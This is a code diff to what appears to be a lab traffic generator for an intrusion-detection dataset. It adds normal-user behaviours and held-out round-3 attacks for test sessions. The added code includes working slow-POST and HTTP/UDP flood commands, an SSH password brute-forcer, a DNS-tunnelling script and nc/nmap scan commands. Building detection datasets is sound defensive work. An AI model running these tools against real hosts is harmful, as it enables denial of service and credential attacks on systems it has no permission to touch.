@@ -42,6 +42,10 @@ ATTACKS = {
     "py_random_scan": ("PORTSCAN", True), "nping_syn_flood": ("DOS", True), "slowloris": ("DOS", True),
     "py_conn_flood": ("DOS", True), "ssh_client_bruteforce": ("BRUTEFORCE", True),
     "dns_tunnel_hex": ("DNS_TUNNEL", True),
+    # round 3: never used before its test sessions
+    "nc_scan": ("PORTSCAN", True), "nmap_fin": ("PORTSCAN", True), "nping_udp_flood": ("DOS", True),
+    "curl_http_flood": ("DOS", True), "py_slow_post": ("DOS", True), "paramiko_bruteforce": ("BRUTEFORCE", True),
+    "dns_tunnel_b64": ("DNS_TUNNEL", True),
 }
 
 
@@ -286,6 +290,26 @@ for _ in range(random.randint(1, 4)):
     MIX = (("browse", 6), ("page", 5), ("download", 1), ("upload", 2), ("dns", 5), ("ping", 1), ("ssh", 2), ("pool", 4),
            ("health", 4), ("ntp", 1), ("failures", 2), ("media", 1), ("quic", 1))
 
+    def longpoll(self):
+        """Push-style clients: several open connections that wait quietly, then get an answer."""
+        return self.py("""
+import socket, sys, time
+ip, host = sys.argv[1:]; held = []
+for _ in range(6):
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(5); s.bind((ip, 0))
+    s.connect((host, 8080)); held.append(s)
+time.sleep(12)
+for s in held: s.sendall(b'poll' * 20); s.recv(4096); s.close()""", self.servers[1], timeout=40)
+
+    def ssh_jobs(self):
+        """A scheduled script: several short, successful SSH commands in a row."""
+        code = 0
+        for _ in range(5):
+            code = ns("client", ["ssh", "-i", "/srv/id", "-b", self.ip, "-o", "StrictHostKeyChecking=no", "-o",
+                                 "UserKnownHostsFile=/dev/null", "-o", "ConnectTimeout=8", f"root@{self.servers[3]}",
+                                 "true"], stdin=subprocess.DEVNULL)[0]
+        return code
+
     def run(self):
         names, weights = zip(*self.MIX)
         weights = [w * self.rng.uniform(0.3, 2) for w in weights]
@@ -363,6 +387,49 @@ for i in range(8):
         try: s.sendall(b'X-a: %d\\r\\n' % i)
         except OSError: pass
 """
+SLOW_POST = """
+import random, socket, sys, time
+ip, dst, n = sys.argv[1:]; held = []
+for _ in range(int(n)):
+    try:
+        s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(2); s.bind((ip, 0))
+        s.connect((dst, 80))
+        s.sendall(b'POST /up HTTP/1.1\\r\\nHost: lab\\r\\nContent-Length: 100000\\r\\n\\r\\n'); held.append(s)
+    except OSError: pass
+end = time.time() + 14
+while time.time() < end:
+    time.sleep(1 + random.random())
+    for s in held:
+        try: s.sendall(b'a' * random.randint(1, 20))
+        except OSError: pass
+"""
+PARAMIKO = """
+import logging, paramiko, socket, sys
+logging.disable(logging.CRITICAL)
+ip, dst, n = sys.argv[1:]; tried = 0
+for i in range(int(n)):
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET); s.settimeout(6); s.bind((ip, 0))
+    t = None
+    try:
+        s.connect((dst, 22)); t = paramiko.Transport(s); t.start_client(timeout=8); t.auth_password('labuser', 'guess-%d' % i)
+    except paramiko.AuthenticationException: tried += 1
+    except (paramiko.SSHException, OSError, EOFError): pass
+    finally: t.close() if t else s.close()
+sys.exit(0 if tried > int(n) // 2 else 1)
+"""
+TUNNEL64 = """
+import base64, os, random, socket, struct, sys, time
+ip, dst, n = sys.argv[1:]
+for i in range(int(n)):                  # a new port each time, as most resolvers do
+    s = socket.socket(socket.AF_INET6 if ':' in ip else socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(0.5); s.bind((ip, 0))
+    data = base64.urlsafe_b64encode(os.urandom(random.randint(60, 110))).decode().rstrip('=')
+    labels = [data[j:j + 60] for j in range(0, len(data), 60)] + ['t', 'tunnel', 'example']
+    q = os.urandom(2) + b'\\x01\\x00\\x00\\x01' + b'\\0' * 6
+    q += b''.join(bytes([len(x)]) + x.encode() for x in labels) + b'\\0' + struct.pack('>HH', 10, 1)     # NULL records
+    try: s.sendto(q, (dst, 53)); s.recv(2048)
+    except OSError: pass
+    s.close(); time.sleep(0.05 + random.random() * 0.3)
+"""
 CONN_FLOOD = """
 import concurrent.futures as cf, socket, sys
 ip, dst, n = sys.argv[1:]
@@ -423,18 +490,30 @@ def attack(name, ip, rng):
                                   "UserKnownHostsFile=/dev/null -o BatchMode=yes -o PubkeyAuthentication=no -o "
                                   "ConnectTimeout=4 user$i@%s true </dev/null; done; true" % (n(20, 40), ip, dst)],
         "dns_tunnel_hex": ["python", "-c", TUNNEL, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(150, 350)), "hex"],
+        "nc_scan": ["sh", "-c", "nc -n -z -w 1 -s %s %s %d-%d; true" % (ip, dst, *(lambda a: (a, a + n(40, 120)))(n(1, 9000)))],
+        "nmap_fin": [*nm, "-sF", "-T4", "-p", f"1-{n(80, 400)}", "--host-timeout", "25s", dst],
+        "nping_udp_flood": ["nping", "--udp", "-S", ip, "-p", str(n(2000, 9000)), "-H", "-N", "--rate",
+                            str(n(150, 500)), "-c", str(n(600, 1500)), "-g", "rand", "--data-length", str(n(20, 900)), dst],
+        "curl_http_flood": ["timeout", "20", "curl", "-s", "--no-keepalive", "-H", "Connection: close", "--interface", ip, "-m", "20", "--parallel",
+                            "--parallel-max", str(n(20, 80)), "-o", "/dev/null",
+                            (f"http://[{dst}]" if v6 else f"http://{dst}") + f"/s?x=[1-{n(600, 1500)}]"],
+        "py_slow_post": ["python", "-c", SLOW_POST, ip, dst, str(n(60, 200))],
+        "paramiko_bruteforce": ["python", "-c", PARAMIKO, ip, dst, str(n(15, 35))],
+        "dns_tunnel_b64": ["python", "-c", TUNNEL64, ip, SERVERS6[0] if v6 else SERVERS4[0], str(n(80, 160))],
     }
     return dst, cmds[name]
 
 
 # Tools that cannot choose a source address, or have no IPv6 support
-IPV4_ONLY = {"hping_syn_flood", "hping_udp_flood", "nping_syn_flood"}
+IPV4_ONLY = {"hping_syn_flood", "hping_udp_flood", "nping_syn_flood", "nping_udp_flood"}
 PRIMARY_SOURCE = {"nmap_connect", "hydra_ssh"}
 
 
 def main():
     sid, split, seed, seconds = sys.argv[1], sys.argv[2], int(sys.argv[3]), int(sys.argv[4])
     chosen = sys.argv[5].split(",")
+    if sid.startswith("r3"):            # round 3 also has normal activity that was not used before
+        User.MIX = (*User.MIX, ("longpoll", 2), ("ssh_jobs", 2))
     for a in chosen:
         if ATTACKS[a][1] and split != "test":
             raise SystemExit(f"{a} is held out for test sessions")
